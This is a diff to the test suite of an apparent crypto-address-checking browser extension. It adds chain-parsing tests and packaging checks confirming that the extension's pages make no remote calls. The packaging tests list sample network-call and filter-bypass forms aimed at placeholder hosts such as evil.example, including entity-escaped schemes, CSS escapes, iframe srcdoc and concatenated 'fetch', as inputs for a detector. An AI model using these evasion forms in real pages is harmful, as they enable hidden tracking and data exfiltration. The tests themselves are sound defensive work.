@@ -204,6 +204,13 @@ console.log('2b. GoPlus errors and partial checks');
 {
   const hyper = await checkAddress(ctx, `eip155:999:${EOA}`);
   check('eip155:999 is read as HyperEVM (a chain Guard reads); its RPC failing → "Partly checked", never "No flags found"', hyper.input.chain === 'hyperevm' && hyper.title === 'Partly checked' && /HyperEVM did not answer/.test(row(hyper, 'type')?.text), JSON.stringify([hyper.title, row(hyper, 'type')]));
+  // R2-N2: the chain names Guard reads but the vendored parser does not know
+  for (const [name, chain, id, label] of [['hyperevm', 'hyperevm', 999, 'HyperEVM'], ['HyperEVM', 'hyperevm', 999, 'HyperEVM'], ['elysium', 'elysium', 99901, 'Elysium']]) {
+    const r = await checkAddress(ctx, `${name}:${EOA}`);
+    const hn = hint(` ${name}:${EOA} `);
+    check(`"${name}:0x…" is accepted as ${label} (chain ${id}), in the hint and in Check`, r.ok && r.input.chain === chain && r.input.chainId === id && r.input.address === EOA && new RegExp(`on ${label}`).test(hn.text) && hn.tone !== 'warn', JSON.stringify([r.input, hn]));
+  }
+  check('… an unknown prefix is still refused as text around an address', !(await checkAddress(ctx, `nochain:${EOA}`)).ok);
   for (const t of [`eip155:4663:${EOA}`, `ethereum:${EOA}@0?value=1`, `eip155:100:${EOA}`]) {
     const r = await checkAddress(ctx, t);
     check(`a chain with no RPC in Guard (${t.slice(0, 16)}…) → "Partly checked", saying the code was not checked`, r.title === 'Partly checked' && r.tone === 'neutral' && /was not checked/.test(r.summary), JSON.stringify([r.title, r.summary]));
@@ -311,7 +318,8 @@ console.log('3b. tampered lists');
   check('untouched build: the malicious-list address is flagged, naming the list and its source', real.tone === 'bad' && /on the Leeway malicious-address list \(source: FBI IC3 PSA I-022625-PSA, 2025-02-26\)/.test(row(real, 'lists')?.text), JSON.stringify(row(real, 'lists')));
 
   const notOn = (r, name) => r.rows.some((x) => x.key === 'lists' && /^Not on /.test(x.text) && x.text.includes(name));
-  const reinstall = (r) => r.rows.some((x) => x.key === 'lists' && /failed its integrity check on load/.test(x.text) && /Reinstall Leeway Guard/.test(x.text));
+  const reinstall = (r) => r.rows.some((x) => x.key === 'lists' && /failed its integrity check on load/.test(x.text) && /Reinstall Leeway Guard/.test(x.text)
+    && /whether this address is on it/.test(x.text) && !/this request/.test(x.text)); // R2-N1: the user pasted an address, not a request
   for (const [file, block, from, to, name, listed] of [
     ['malicious-list.js', 'export const MALICIOUS = {', 703, 702, 'Leeway malicious-address list', MAL],
     ['sanctions-list.js', 'export const SANCTIONS = {', 127, 126, 'OFAC SDN', SANCTIONED],
@@ -466,6 +474,33 @@ console.log('7. packaging');
   const hostileJs = { fetch: 'fetch("https://evil.example/")', XMLHttpRequest: 'new XMLHttpRequest()', 'new Image': 'new Image().src = "https://evil.example/p"', '.src =': 'el.src = "https://evil.example/p"', sendBeacon: 'navigator.sendBeacon("https://evil.example/", "x")', WebSocket: 'new WebSocket("wss://evil.example/")', EventSource: 'new EventSource("/x")', 'import()': 'import("https://evil.example/m.js")' };
   const missedJs = Object.entries(hostileJs).filter(([, j]) => !pageScriptRemote(j).length).map(([k]) => k);
   check(`… and every network call in a page-side script (${Object.keys(hostileJs).length})`, !missedJs.length, missedJs.join('; '));
+  // the review's round-2 bypasses (R2-S1): URL-parser and escape forms. The CSP meta tag below is what the browser enforces.
+  const escaped = {
+    'https: with no slashes': '<img src="https:e1.example/p.gif">',
+    'an HTML entity in the scheme': '<img src="&#104;ttps://e2.example/p.gif">',
+    'a tab in the scheme': '<img src="ht\ttps://e3.example/p.gif">',
+    'backslashes for slashes': '<img src="https:\\\\e6.example/p.gif">',
+    '&colon;': '<img src="https&colon;//e7.example/p.gif">',
+    'a comment ending in --!>': '<!-- x --!><img src="https://e8.example/p.gif">',
+    'iframe srcdoc': '<iframe srcdoc="&lt;img src=https://e9.example/p.gif&gt;"></iframe>',
+  };
+  const missedEsc = Object.entries(escaped).filter(([, h]) => !htmlRemote(h).length).map(([k]) => k);
+  check(`… the escaped page forms from the review (${Object.keys(escaped).length})`, !missedEsc.length, missedEsc.join('; '));
+  const escapedCss = { 'CSS escape in @import': '@\\69mport "https://e5.example/a.css";', 'CSS escape in url()': '.a{background:url(\\68ttps://e4.example/b.png)}' };
+  const missedEscCss = Object.entries(escapedCss).filter(([, c]) => !cssRemote(c).length).map(([k]) => k);
+  check(`… the escaped stylesheet forms (${Object.keys(escapedCss).length}), while url(#id) and a local font stay clean`, !missedEscCss.length && !cssRemote('.a{fill:url(#g)} @font-face{src:url(InstrumentSans.woff2)}').length, missedEscCss.join('; '));
+  const escapedJs = { 'fetch.call': 'fetch.call(window, u)', 'fe + tch': 'window["fe" + "tch"](u)', '.href =': 'link.href = u', 'setAttribute src': "img.setAttribute('src', u)", 'Object.assign(img)': 'Object.assign(img, { src: u })', backgroundImage: 'el.style.backgroundImage = u', 'new Audio': 'new Audio(u)', 'new FontFace': 'new FontFace("x", u)' };
+  const missedEscJs = Object.entries(escapedJs).filter(([, j]) => !pageScriptRemote(j).length).map(([k]) => k);
+  check(`… the indirect script forms (${Object.keys(escapedJs).length})`, !missedEscJs.length, missedEscJs.join('; '));
+  const { PAGE_CSP, pageCsp } = await import('../scripts/remote-check.mjs');
+  const EXPECTED_CSP = "default-src 'self'; connect-src 'none'; img-src 'self' data:; style-src 'self'; font-src 'self'; object-src 'none'; base-uri 'none'; form-action 'none'";
+  for (const page of ['popup.html', 'welcome.html']) {
+    const html = fs.readFileSync(path.join(ext, page), 'utf8');
+    const csp = pageCsp(html);
+    check(`${page} carries exactly one CSP meta tag, exactly "${EXPECTED_CSP}", before anything that loads`, PAGE_CSP === EXPECTED_CSP && csp.length === 1 && csp[0] === EXPECTED_CSP
+      && html.indexOf('http-equiv="Content-Security-Policy"') < html.search(/<(?:link|script|style|img)\b/i), JSON.stringify(csp));
+  }
+  check('pack.mjs refuses a page without the exact CSP', /pageCsp\(/.test(pack) && /PAGE_CSP/.test(pack));
   check('the real pages, stylesheets and page-side scripts are clean', !htmlRemote(fs.readFileSync(path.join(ext, 'popup.html'), 'utf8')).length && !htmlRemote(fs.readFileSync(path.join(ext, 'welcome.html'), 'utf8')).length
     && ['popup.css', 'welcome.css', 'fonts/fonts.css'].every((f) => !cssRemote(fs.readFileSync(path.join(ext, f), 'utf8')).length)
     && ['popup.js', 'welcome.js', 'lib/check-hint.js', 'lib/check-input.js'].every((f) => !pageScriptRemote(fs.readFileSync(path.join(ext, f), 'utf8')).length));
